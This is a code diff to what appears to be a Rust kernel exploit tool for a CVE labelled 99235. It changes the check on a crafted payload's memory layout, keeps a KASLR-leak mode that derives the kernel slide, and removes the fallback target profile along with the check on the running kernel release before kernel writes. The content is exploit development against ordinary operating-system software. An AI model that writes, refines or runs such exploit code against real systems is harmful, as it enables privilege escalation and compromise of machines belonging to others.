@@ -711,7 +711,13 @@ fn verify_slot(
         h3t + ctx.profile.evd_list,
         ((h3t + ctx.profile.evd_list) & 0xff) as u8,
     );
-    ok &= kvp("tef_flags", pay + 0x100 + k.tef_flags + 8, 0x41, 0);
+    // tef_flags is an 8-byte union at layouts where sm_ref/tm_ref follow it.
+    // kv() reads one adjacent byte past the field; expect the ref written by
+    // build_payload, not a literal zero (which rejects valid profiles).
+    let flags_next = u8::from(
+        k.tef_sm_ref == k.tef_flags + 8 || k.tef_tm_ref == k.tef_flags + 8,
+    );
+    ok &= kvp("tef_flags", pay + 0x100 + k.tef_flags + 8, 0x41, flags_next);
     ok &= kvp("tef_smref", pay + 0x100 + k.tef_sm_ref + 8, 0x0000_0001_0000_0001, 0);
     ok &= kvp("tef_tmref", pay + 0x100 + k.tef_tm_ref + 8, 1, 0);
     ok &= kvp("tp", pay + 0x200 + k.tec_tp + 8, pay + 0x580, 0);
@@ -1553,8 +1559,7 @@ fn main() {
     }
     if args[1].eq_ignore_ascii_case("kaslrleak") {
         let profile = match Profile::from_env() {
-            Ok(Some(p)) => p,
-            Ok(None) => Profile::target(),
+            Ok(p) => p,
             Err(e) => { eprintln!("99235 kaslrleak profile error: {e}"); std::process::exit(78); }
         };
         match derive_slide(&profile) {
@@ -1572,30 +1577,16 @@ fn main() {
         .get(2)
         .and_then(|s| s.parse::<usize>().ok())
         .unwrap_or(400);
-    let (profile, profile_from_env) = match Profile::from_env() {
-        Ok(Some(profile)) => {
+    let profile = match Profile::from_env() {
+        Ok(profile) => {
             eprintln!("profile release={} path=env", profile.release);
-            (profile, true)
+            profile
         }
-        Ok(None) => (Profile::target(), false),
         Err(e) => {
             eprintln!("99235 profile error: {e}; refusing before any kernel write");
             std::process::exit(78);
         }
     };
-    if !profile_from_env
-        && std::env::var("CVE99235_IGNORE_RELEASE")
-            .map(|v| v.trim() == "1")
-            .unwrap_or(false)
-            == false
-    {
-        if let Ok(running) = profile::running_release() {
-            if let Err(e) = profile.validate_release(&running) {
-                eprintln!("{e}; set CVE99235_PROFILE or CVE99235_IGNORE_RELEASE=1");
-                std::process::exit(78);
-            }
-        }
-    }
     if auto_slide {
         match derive_slide(&profile) {
             Ok(s) => {
